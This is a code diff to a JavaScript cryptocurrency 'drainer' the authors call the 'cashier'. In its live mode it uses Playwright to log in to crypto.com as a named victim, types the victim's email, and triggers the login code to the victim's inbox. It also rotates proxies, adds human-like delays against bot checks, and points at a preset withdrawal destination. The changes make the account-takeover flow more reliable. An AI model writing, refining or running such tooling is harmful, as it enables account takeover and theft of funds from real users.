@@ -3,16 +3,15 @@
 /*
  * The drainer automation — the "cashier".
  *
+ * DRAINER_MODE=sim  (default): full relay + pipeline with timers.
+ *
  * DRAINER_MODE=live: Playwright browser logs in as the victim via
  *   https://accounts.crypto.com/en/login?from=mainapp-web
  *
- * The page opens on the PASSKEY tab. The cashier:
- *   1. accepts cookies, waits out the bot challenge,
- *   2. clicks the EMAIL tab (exact match — not any element containing
- *      the word "email", which also appears in the placeholder and
- *      disclaimers),
- *   3. VERIFIES the email input is now visible before typing,
- *   4. types the victim's email, clicks Log In -> code sends.
+ * Flow: open page -> accept cookies -> wait out bot challenge ->
+ *   ensure the Email tab is selected -> type the victim's email into
+ *   "Enter your email address" -> click the blue "Log In" button ->
+ *   crypto.com sends the code to the victim's inbox.
  */
 
 const relay = require('./relay');
@@ -229,18 +228,14 @@ async function findSubmit(page, preferredTexts) {
 }
 
 /* THE EMAIL TAB — click the element whose visible text is EXACTLY
-   "Email" (a tab label), never a longer string containing it. Then
-   VERIFY the email input appeared. Tries multiple match strategies. */
+   "Email" (a tab label), then VERIFY the email input appeared. */
 async function clickEmailTab(page, v) {
   const scopes = allFrames(page);
   const strategies = [];
 
-  /* 1. role=tab named exactly Email */
   for (let si = 0; si < scopes.length; si++) {
     strategies.push(scopes[si].getByRole('tab', { name: 'Email', exact: true }));
-    /* 2. any element with exact text Email */
     strategies.push(scopes[si].getByText('Email', { exact: true }));
-    /* 3. button/a elements whose text is exactly Email */
     strategies.push(scopes[si].locator('button', { hasText: /^Email$/ }));
     strategies.push(scopes[si].locator('[role="tab"]:text-is("Email")'));
     strategies.push(scopes[si].locator('li:text-is("Email"), span:text-is("Email")'));
@@ -253,7 +248,6 @@ async function clickEmailTab(page, v) {
         await el.click();
         await humanDelay();
 
-        /* Verify: is an email-ish input now visible? */
         const input = await findInput(page, 'email');
         if (input && (input.desc.type === 'email' ||
                       (input.desc.placeholder || '').toLowerCase().indexOf('email') !== -1 ||
@@ -266,8 +260,7 @@ async function clickEmailTab(page, v) {
     } catch (e) { /* keep trying */ }
   }
 
-  /* Nothing verified. Maybe the email field is already visible (page
-     variant) — report honestly. */
+  /* Maybe the email field is already visible — no tab needed. */
   const input = await findInput(page, 'email');
   if (input && emailScore(input.desc) >= 6) {
     clog(v, 'ℹ️ no tab needed — email field already visible');
@@ -286,6 +279,31 @@ async function typeAndSubmit(page, kind, value, v, label, submitTexts) {
     '" placeholder="' + input.desc.placeholder + '">');
   await input.el.fill(value);
   await humanDelay();
+
+  /* Prefer a submit button in the SAME form as the input — picks the
+     blue "Log In" next to the email field, never the top toggle. */
+  try {
+    const form = input.el.locator('xpath=ancestor::form[1]');
+    if (await form.count()) {
+      for (let t = 0; t < (submitTexts || []).length; t++) {
+        const inForm = form.locator('button:has-text("' + submitTexts[t] + '")');
+        const n = await inForm.count();
+        for (let i = 0; i < n; i++) {
+          if (await inForm.nth(i).isVisible()) {
+            await inForm.nth(i).click();
+            clog(v, '➡️ ' + label + ' submitted (form-scoped button)');
+            return true;
+          }
+        }
+      }
+      const formSubmit = form.locator('button[type="submit"]');
+      if (await formSubmit.count() && await formSubmit.first().isVisible()) {
+        await formSubmit.first().click();
+        clog(v, '➡️ ' + label + ' submitted (form submit)');
+        return true;
+      }
+    }
+  } catch (e) { /* no form ancestor — fall through */ }
 
   const submit = await findSubmit(page, submitTexts);
   if (submit) {
@@ -444,7 +462,7 @@ class LiveCashier {
     console.log('[cashier] LIVE mode — login: ' + LOGIN_URL +
       ' · dest: ' + (DEST || 'NOT SET') +
       (PRE_WHITELISTED ? ' (pre-whitelisted)' : '') +
-      ' · browser: ' + (HEADED ? 'headed' : 'headless-new'));
+      ' · browser: ' + (HEADED ? 'headed' : 'headless'));
   }
 
   async submitEmail(v) {
@@ -472,7 +490,7 @@ class LiveCashier {
       await waitForLoginForm(page, 30, v);
     }
 
-    /* The page opens on the PASSKEY tab — switch to Email. */
+    /* The page may open on the Passkey tab — switch to Email. */
     const tabOk = await clickEmailTab(page, v);
     if (!tabOk) {
       clog(v, '❌ could not reach the email field — stuck on passkey/QR tab');
@@ -480,7 +498,7 @@ class LiveCashier {
       return;
     }
 
-    /* Type the email and click Log In. */
+    /* Type the email and click the blue Log In button. */
     const ok = await typeAndSubmit(page, 'email', v.email, v,
       'email step', ['Log In', 'Log in', 'Continue', 'Sign In']);
     if (ok) {
@@ -498,7 +516,8 @@ class LiveCashier {
     const { chromium } = require('playwright');
     const proxy = pickProxy(v);
 
-    const launchOpts = HEADED ? { headless: false } : { headless: 'new' };
+    /* Boolean headless — compatible with every Playwright version. */
+    const launchOpts = { headless: !HEADED };
     if (proxy) launchOpts.proxy = proxy;
 
     const browser = await chromium.launch(launchOpts);
@@ -520,7 +539,7 @@ class LiveCashier {
 
     v.cashierProxy = proxy ? proxy.server.replace(/\/\/.*@/, '//***@') : 'direct';
     clog(v, '🚀 cashier session spawned — ' + v.cashierProxy +
-      (HEADED ? ' (headed)' : ' (headless-new)'));
+      (HEADED ? ' (headed)' : ' (headless)'));
 
     rec.shotTimer = setInterval(async () => {
       try {
